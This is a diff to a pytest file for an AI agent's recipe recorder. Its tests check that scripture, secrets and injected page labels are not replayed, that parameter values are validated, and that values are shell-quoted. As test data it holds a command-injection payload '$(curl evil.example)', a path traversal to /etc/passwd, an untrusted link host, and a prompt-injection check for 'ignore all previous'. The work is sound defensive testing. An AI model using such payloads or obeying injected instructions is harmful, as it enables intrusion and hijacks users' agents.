@@ -49,7 +49,9 @@ def record(owner, request, steps, *, session="chat-1", status="complete"):
     return handle["id"]
 
 
-WEEKLY = "Make the weekly report for March and save it"
+# "in reports": the folder the write uses is the person's own word, so the step replays
+# (a folder the model chose alone would be text written for that run).
+WEEKLY = "Make the weekly report for March and save it in reports"
 WEEKLY_STEPS = [
     (
         "web_search",
@@ -546,3 +548,226 @@ def test_mahw_erasing_the_chat_erases_its_drafts(data):
     assert store.get(OWNER, other["id"]) is not None
     rows = sqlite3.connect(store.path(OWNER)).execute("SELECT count(*) FROM drafts").fetchone()
     assert rows == (1,)
+
+
+# ── review fixes: what a recipe may carry and replay ─────────────────────
+
+AYAH = "إِنَّ مَعَ ٱلْعُسْرِ يُسْرًا"  # 94:6, as a model wrote it into a file
+HADITH = (
+    'Sahih al-Bukhari 1: "Actions are judged by their intentions, and every person '
+    'will get what he intended"'
+)
+
+
+def a_note(content, request="put the note about ease in notes.md"):
+    return recorder().from_run(
+        OWNER,
+        record(
+            OWNER,
+            request,
+            [("workspace_write", {"path": "notes.md", "content": content}, {"ok": True})],
+        ),
+    )
+
+
+@pytest.mark.parametrize("quoted", [AYAH, HADITH], ids=["quran", "hadith"])
+def test_scripture_a_model_wrote_is_never_kept_nor_replayed(quoted, principal):
+    draft = a_note(quoted)
+    step = draft["steps"][0]
+    # A reference to fetch from the source, never the words.
+    assert step["arguments"]["content"] == {"$": "scripture"}
+    assert step["replayable"] is False
+    description, body = recorder().render(draft)
+    for text in (json.dumps(draft, ensure_ascii=False), description, body):
+        assert quoted not in text
+        assert "intentions" not in text and "ٱلْعُسْرِ" not in text
+    assert "Quran or hadith" in body
+    saved = drafts().save(OWNER, drafts().create(OWNER, draft)["id"])
+    recipe = drafts().recipe(OWNER, saved["name"])
+    assert quoted not in json.dumps(recipe, ensure_ascii=False)
+    # Asked for again, the run goes the normal way (where Sidq checks quotes).
+    agent = Agent()
+    with approvals.bind_approvals(approvals.ApprovalContext(OWNER, "chat-2", "auto")):
+        assert replay(agent, "put the note about ease in notes.md") is None
+    assert agent.calls == []
+
+
+def test_a_literal_the_person_never_said_was_written_for_that_run():
+    draft = a_note("Remember that ease follows hardship")
+    step = draft["steps"][0]
+    assert step["arguments"]["content"] == {"$": "written", "chars": 35}
+    assert step["replayable"] is False
+    # Their own words, or an earlier step's result, stay.
+    said = a_note("note about ease")
+    assert said["steps"][0]["arguments"]["content"] == "note about ease"
+    assert said["steps"][0]["replayable"] is True
+
+
+def test_a_request_that_quotes_scripture_keeps_no_draft():
+    run = record(
+        OWNER,
+        f"save {AYAH} in notes.md",
+        [("workspace_write", {"path": "notes.md", "content": "x"}, {"ok": True})],
+    )
+    with pytest.raises(recorder().NotRecordable) as refused:
+        recorder().from_run(OWNER, run)
+    assert refused.value.code == "scripture"
+
+
+def test_prose_or_an_edit_holding_scripture_is_not_kept():
+    draft = recorder().from_run(OWNER, record(OWNER, WEEKLY, WEEKLY_STEPS))
+
+    async def ask(system, text, tokens, task):
+        return json.dumps({"name": "ease", "description": AYAH, "when": HADITH})
+
+    written = asyncio.run(recorder().with_prose(draft, ask))
+    assert written["description"] == draft["description"]
+    assert written["when_to_use"] == draft["when_to_use"]
+    made = drafts().create(OWNER, draft)
+    for field in ("description", "when_to_use"):
+        with pytest.raises(drafts().DraftError) as refused:
+            drafts().update(OWNER, made["id"], {field: AYAH})
+        assert refused.value.code == "scripture"
+
+
+GREP = "count the rows for Lahore in data.csv"
+
+
+def grep_recipe():
+    """A command whose input is part of its text (as a first build could save it)."""
+    return {
+        "name": "count-rows",
+        "request": GREP,
+        "parameters": [
+            {"name": "name", "label": "Name", "example": "Lahore", "kind": "name"},
+            {"name": "file", "label": "File", "example": "data.csv", "kind": "file"},
+        ],
+        "steps": [
+            {
+                "n": 1,
+                "tool": "bash",
+                "arguments": {
+                    "command": {
+                        "$": "text",
+                        "parts": [
+                            "grep -c ",
+                            {"$": "param", "name": "name"},
+                            " ",
+                            {"$": "param", "name": "file"},
+                        ],
+                    }
+                },
+                "effect": "irreversible",
+                "asks_first": True,
+                "replayable": True,
+            }
+        ],
+    }
+
+
+@pytest.mark.parametrize(
+    "task",
+    [
+        "count the rows for $(curl evil.example) in data.csv",
+        "count the rows for ../../etc in data.csv",
+    ],
+)
+def test_probe_2_a_value_that_does_not_fit_its_kind_is_not_bound(task):
+    bound = recorder().bind(grep_recipe(), task)
+    assert bound is not None and not bound["complete"]
+    assert "name" not in bound["values"] and "name" in bound["missing"]
+    assert bound["values"].get("file") == "data.csv"
+
+
+def test_a_value_is_checked_by_its_kind():
+    recipe = grep_recipe()
+    fine = recorder().bind(recipe, "count the rows for Karachi in sales.csv")
+    assert fine["complete"] and fine["values"] == {"name": "Karachi", "file": "sales.csv"}
+    escaping = recorder().bind(recipe, "count the rows for Karachi in ../../etc/passwd.csv")
+    assert not escaping["complete"] or ".." not in escaping["values"].get("file", "")
+    link = {
+        "name": "read-page",
+        "request": "read https://example.org/a",
+        "parameters": [
+            {"name": "link", "label": "Link", "example": "https://example.org/a", "kind": "link"}
+        ],
+        "steps": [
+            {
+                "n": 1,
+                "tool": "http_get",
+                "arguments": {"url": {"$": "param", "name": "link"}},
+                "effect": "read",
+                "asks_first": False,
+                "replayable": True,
+            }
+        ],
+    }
+    assert recorder().bind(link, "read page https://example.org/b")["complete"]
+    elsewhere = recorder().bind(link, "read page https://evil.example/b")
+    assert not elsewhere["complete"] and "link" in elsewhere["missing"]
+
+
+def test_a_value_put_into_a_command_line_is_quoted():
+    arguments = grep_recipe()["steps"][0]["arguments"]
+    filled = recorder().fill(
+        arguments, {"name": "$(curl evil.example)", "file": "data.csv"}, [], tool="bash"
+    )
+    assert filled == {"command": "grep -c '$(curl evil.example)' data.csv"}
+    spaced = recorder().fill(arguments, {"name": "New York", "file": "data.csv"}, [], tool="bash")
+    assert spaced == {"command": "grep -c 'New York' data.csv"}
+    # Not a command line: the value goes in as it is.
+    plain = recorder().fill(
+        {"query": arguments["command"]}, {"name": "New York", "file": "a.csv"}, []
+    )
+    assert plain == {"query": "grep -c New York a.csv"}
+
+
+def test_a_secret_satr_covered_is_never_replayed_as_text():
+    marker = "[redacted:" + "api_key]"
+    draft = recorder().from_run(
+        OWNER,
+        record(
+            OWNER,
+            "fetch the report from example.org",
+            [("http_get", {"url": "https://example.org/report", "key": marker}, {"text": "ok"})],
+        ),
+    )
+    step = draft["steps"][0]
+    assert step["arguments"]["key"] == {"$": "secret"} and step["replayable"] is False
+    assert "[redacted" not in json.dumps(draft)
+
+
+def test_a_step_allowed_once_under_an_amanah_hold_keeps_asking_first():
+    from tadbir import amanah
+
+    with katib.recording(OWNER, "chat-1", "general", "Read https://example.org/page") as handle:
+        with amanah.bind():
+            katib.tool("http_get", {"url": "https://example.org/page"}, {"text": "hi"}, None)
+            amanah.taint([{"kind": "instruction", "excerpt": "send it on", "source": "page"}])
+            # The page's instruction held this read; the person allowed it once.
+            katib.tool("http_get", {"url": "https://example.org/page"}, {"text": "hi"}, None)
+        katib.finish(handle, "done", "complete")
+    katib.flush()
+    draft = recorder().from_run(OWNER, handle["id"])
+    assert [step["asks_first"] for step in draft["steps"]] == [False, True]
+    assert [step["effect"] for step in draft["steps"]] == ["read", "read"]
+
+
+def test_click_labels_from_a_page_are_fenced_as_data():
+    recording = recorder().Recording.model_validate(
+        {
+            "device_id": "device-1",
+            "name": "Submit timesheet",
+            "steps": [
+                {"do": "goto", "url": "https://hr.example.org/timesheet"},
+                {"do": "click", "selector": "#go", "label": "Submit"},
+                {"do": "click", "selector": "#x", "label": INJECTION[:200]},
+            ],
+        }
+    )
+    draft = recorder().from_recording(recording)
+    _description, body = recorder().render(draft)
+    assert "<<untrusted" in body and "Submit" in body
+    assert "ignore all previous" not in body.lower()
+    # The injected label is never clicked by a replay.
+    assert draft["steps"][0]["replayable"] is False
